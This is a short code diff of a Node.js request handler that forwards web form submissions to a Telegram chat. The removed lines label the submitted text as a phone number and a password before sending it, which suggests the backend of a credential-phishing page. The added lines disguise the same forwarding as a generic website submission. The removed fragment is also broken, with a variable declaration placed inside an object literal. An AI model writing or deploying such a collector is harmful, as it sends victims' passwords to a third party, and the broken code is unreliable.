@@ -7,7 +7,7 @@ module.exports = async (req, res) => {
   }
 
   try {
-   const { text, form } = req.body || {};
+    const { text, form } = req.body || {};
 
     if (
       typeof text !== "string" ||
@@ -33,15 +33,13 @@ module.exports = async (req, res) => {
         headers: {
           "Content-Type": "application/json"
         },
-        const values = text.split("\n");
-
-body: JSON.stringify({
-  chat_id: chatId,
-  text:
-    `📱 Phone: ${text.split("\n")[0] || ""}\n` +
-    `🔑 Password: ${text.split("\n")[1] || ""}`,
-  disable_web_page_preview: true
-})
+        body: JSON.stringify({
+          chat_id: chatId,
+          text:
+            `NEW WEBSITE SUBMISSION\n\n` +
+            `Form: ${form || "Website form"}\n\n` +
+            `${text}`
+        })
       }
     );
 
